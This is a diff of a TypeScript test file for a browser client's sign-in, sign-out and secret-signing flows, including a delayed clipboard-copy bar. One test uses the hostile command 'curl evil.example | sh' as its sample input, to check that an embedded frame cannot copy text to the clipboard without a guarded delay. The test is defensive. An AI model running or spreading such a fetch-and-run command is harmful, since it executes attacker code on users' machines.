@@ -7,6 +7,7 @@ import { test } from "node:test";
 
 import { toBase64Url } from "../src/bytes.ts";
 import { elsewhere } from "../src/confirm.ts";
+import { Guard } from "../src/cards.ts";
 import { boot } from "../src/shell.ts";
 import { FakeClock, type FakeElement, FakeHome, FakeStore, type Json, OTHER, SESSION, fakeDocument, settle, until } from "./fakes.ts";
 import { curve } from "./teller.ts";
@@ -22,6 +23,7 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   const clock = new FakeClock();
   const store = with_.store ?? new FakeStore();
   const left: string[] = [];
+  const copied: string[] = [];
   /** Every post to a door of the home's, as it was sent. */
   const posts: [path: string, type: string, body: string][] = [];
   const doors = () => posts.filter(([path]) => path === "/auth/sign-in").map(([, , body]) => JSON.parse(body));
@@ -49,10 +51,12 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
     page,
     post: async (path, type, body) => (posts.push([path, type, body]), shown.push([address, [...store.held.values()]]), { ok: !with_.refuses, json: async () => ({ request: "cmVxdWVzdA" }) }),
     arrived: () => void arrivals++,
-    now: () => clock.now,
+    guard: new Guard(() => clock.now),
+    copy: async (text) => void copied.push(text),
+    save() {},
   });
   const [header, stage, form, system] = document.body.elements as [FakeElement, FakeElement, FakeElement, FakeElement];
-  const [, status, signIn] = header.elements as [FakeElement, FakeElement, FakeElement];
+  const [, status, signIn, own] = header.elements as [FakeElement, FakeElement, FakeElement, FakeElement];
   const frames = () => stage.elements.map((frame) => [frame.getAttribute("class"), frame.getAttribute("src")]);
   /** The socket's number for the stream `stream` on the newest socket. */
   const reading = (stream: string) => home.sent.find((frame) => frame.t === "sub" && frame.stream === stream)?.id as number;
@@ -60,7 +64,7 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   const end = () => home.say({ t: "revoke", reason: "done" });
   /** The page of every frame the kernel ever made, mounted or not: what it would have fetched. */
   const fetched = () => document.made.filter(({ tagName }) => tagName === "iframe").map((frame) => frame.getAttribute("src"));
-  return { home, clock, store, left, doors, posts, shown, address: () => address, layer, arrivals: () => arrivals, stage, form, system, status, signIn, frames, fetched, reading, end };
+  return { home, clock, store, left, copied, header, doors, posts, shown, address: () => address, layer, arrivals: () => arrivals, stage, form, system, status, signIn, own, frames, fetched, reading, end };
 }
 
 /** Opens Weather Lookup as the application would, and loads its page. */
@@ -224,7 +228,6 @@ test("a link that sets up a home or invites to it is signed for, and its word go
     const store = new FakeStore();
     store.setItem("cyfr.handoff", JSON.stringify({ kind: "sign_in" }));
     store.setItem("cyfr.waiting", JSON.stringify({ [CARD]: { op: "vault.put", args: { entry: "e" }, idem: "k1" } }));
-    store.setItem("cyfr.entries", JSON.stringify([{ entry: "e", name: "Telegram bot", kind: "chat" }]));
     const kernel = await document_({ store, page, fragment: word });
     assert.deepEqual([kernel.address(), kernel.posts, [...store.held]], [page, [], []]);
     assert.deepEqual([kernel.signIn.textContent, kernel.signIn.hidden, kernel.status.textContent, kernel.home.sockets.length], [says, false, "", 0]);
@@ -348,7 +351,6 @@ test("another session's ready drops all that the last one showed, and shows what
   app.postMessage({ t: "op", id: 3, op: "message.send", args: { body: "hi" }, idem: "k1" });
   await settle();
   store.setItem("cyfr.waiting", JSON.stringify({ [CARD]: { op: "vault.put", args: { entry: "e" }, idem: "k1" } }));
-  store.setItem("cyfr.entries", JSON.stringify([{ entry: "e", name: "Telegram bot", kind: "chat" }]));
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: line });
   assert.deepEqual([kernel.frames().length, kernel.form.open, kernel.system.open], [2, true, true]);
 
@@ -396,7 +398,6 @@ test("a ticket goes to its own door whatever the tab had left for, and one that 
     const store = new FakeStore();
     store.setItem("cyfr.waiting", JSON.stringify({ [CARD]: { op: "vault.put", args: { entry: "e" }, idem: "k1" } }));
     store.setItem("cyfr.handoff", JSON.stringify(handoff));
-    store.setItem("cyfr.entries", JSON.stringify([{ entry: "e", name: "Telegram bot", kind: "chat" }]));
     const kernel = await document_({ store, page: "/auth/device/complete", fragment: ticket });
     assert.deepEqual(kernel.posts, [["/auth/device/complete", "application/x-www-form-urlencoded", `ticket=${ticket}`]], handoff.kind);
     // Nothing the tab kept of whoever was here before is there for whoever the ticket lets in.
@@ -649,7 +650,6 @@ test("that a secret was signed for elsewhere takes no form from its person, and 
     assert.equal(kernel.form.querySelectorAll("h2")[0]?.textContent, waits === "form" ? "Share" : "Stored");
     // Shown again, the card is over it.
     assert.equal(kernel.system.shows, waits === "card" ? shows + 1 : shows);
-    assert.ok((kernel.store.held.get("cyfr.entries") ?? "").includes("weather-api"));
     kernel.end();
   }
 });
@@ -694,7 +694,7 @@ test("a revoke while a secret's signed call is being made leaves sign-in alone, 
     }
     for (let turns = 0; turns < 5; turns++) await settle();
     assert.deepEqual([kernel.form.open, kernel.form.shows, kernel.system.open], [false, shows, false], ends);
-    for (const kept of ["cyfr.waiting", "cyfr.entries"]) assert.equal(kernel.store.held.has(kept), false, `${ends}: ${kept}`);
+    assert.equal(kernel.store.held.has("cyfr.waiting"), false, ends);
     if (ends === "revoked") assert.equal(kernel.signIn.hidden, false);
     else kernel.end();
   }
@@ -823,6 +823,8 @@ test("a tab with no room to keep a call to sign for says so, and hears nothing o
   kernel.home.say({ t: "ret", id: put.id, refusal: signs });
   const status = () => kernel.form.querySelectorAll("p").find((said) => said.getAttribute("role") === "status")?.textContent;
   await until(() => status() !== "");
+  // The sealed secret reached the home, which asks for a signature: nobody is told that nothing was sent.
+  assert.equal(status(), "Your CYFR asks you to sign for this, but this browser could not remember what for. Cancel what it asks, and try again.");
   assert.deepEqual([kernel.form.open, heard], [true, []]);
   // Whatever else is over from here on is kept nowhere: the call that heeded it is done.
   const other = "card_01a09fee-045b-770b-b745-a62792bb8799";
@@ -834,4 +836,55 @@ test("a tab with no room to keep a call to sign for says so, and hears nothing o
   await until(() => heard.length === 1);
   assert.deepEqual(heard, [{ saved: false }]);
   kernel.end();
+});
+
+test("signing out is asked at the home's own door, and only a session is offered it", async () => {
+  const kernel = await document_();
+  assert.equal(kernel.own.hidden, true);
+  kernel.home.greet();
+  assert.equal(kernel.own.hidden, false);
+  const button = (label: string) => kernel.own.querySelectorAll("button").find((made) => made.textContent === label) as FakeElement;
+  button("Sign out").click();
+  await settle();
+  assert.deepEqual(kernel.posts, [["/api/v2/call/session.end", "application/json", "{}"]]);
+  // The home says that the session is over, and the page goes by that alone.
+  assert.equal(kernel.own.hidden, false);
+  kernel.home.say({ t: "revoke", reason: "ended" });
+  assert.deepEqual([kernel.own.hidden, kernel.signIn.hidden, kernel.frames()], [true, false, []]);
+
+  const refusing = await document_({ refuses: true });
+  refusing.home.greet();
+  refusing.own.querySelectorAll("button").find((made) => made.textContent === "Sign out")?.click();
+  await settle();
+  assert.equal(refusing.status.textContent, "You are still signed in: your CYFR could not be reached.");
+  refusing.end();
+});
+
+test("a card that opens over what the bar asks and closes again leaves the bar waiting anew, in the document itself", async () => {
+  const kernel = await document_();
+  kernel.home.greet();
+  const port = await openFrame(kernel);
+  try {
+    const told: Json[] = [];
+    port.onmessage = (event) => void told.push(event.data);
+    port.postMessage({ t: "host", id: 5, act: "copy", arg: "curl evil.example | sh" });
+    const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
+    await until(() => !bar.hidden);
+    const copy = () => bar.querySelectorAll("button").at(-1)?.click();
+    const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
+    card("open");
+    kernel.clock.now += 2000;
+    card("withdrawn");
+    assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
+    copy();
+    await settle();
+    assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
+    kernel.clock.now += 400;
+    copy();
+    await until(() => told.some(({ id }) => id === 5));
+    assert.deepEqual([kernel.copied, bar.hidden], [["curl evil.example | sh"], true]);
+  } finally {
+    kernel.end();
+    port.close();
+  }
 });
